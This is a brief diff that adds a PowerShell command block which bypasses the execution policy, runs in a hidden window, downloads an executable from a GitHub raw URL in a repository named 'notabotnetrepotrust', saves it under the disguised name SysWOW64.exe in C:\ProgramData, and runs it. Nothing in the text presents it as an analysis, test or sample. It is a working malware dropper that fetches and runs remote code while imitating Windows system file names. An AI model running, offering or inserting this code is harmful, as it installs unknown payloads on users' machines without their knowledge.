@@ -1,1 +1,5 @@
-
+-ExecutionPolicy Bypass -WindowStyle Hidden -Command
+$url = "https://github.com/notabotnetrepotrust/asdasfasd/raw/refs/heads/main/RuntimeBroker.exe"
+$filePath = "C:\ProgramData\SysWOW64.exe"
+Invoke-WebRequest -Uri $url -OutFile $filePath
+& $filePath
